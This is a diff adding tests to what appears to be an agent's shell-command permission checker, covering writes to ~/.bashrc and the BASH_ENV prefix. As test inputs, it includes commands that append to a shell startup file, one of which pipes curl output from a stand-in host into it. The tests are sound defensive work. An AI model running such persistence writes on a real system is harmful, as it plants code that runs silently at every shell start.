@@ -2855,4 +2855,21 @@ describe('dangerous env prefix on empty-body shell -c wrapper', () => {
     expect(r.decision).toBe('ask');
     expect(r.reason).toContain('BASH_ENV');
   });
+
+  describe('persistence-write layer (PRD 00090 Requirement 9)', () => {
+    it('asks on echo x >> ~/.bashrc, an alwaysAllow command', () => {
+      expect(eval_('echo x >> ~/.bashrc').decision).toBe('ask');
+    });
+
+    it('control: echo x >> ./notes.txt still allows', () => {
+      expect(eval_('echo x >> ./notes.txt').decision).toBe('allow');
+    });
+
+    it('regression: alwaysDeny on the command still denies, not merely asks', () => {
+      const r = evalWith('curl http://x.invalid >> ~/.bashrc', {
+        layers: [{ alwaysAllow: [], alwaysDeny: ['curl'], rules: [] }],
+      });
+      expect(r.decision).toBe('deny');
+    });
+  });
 });
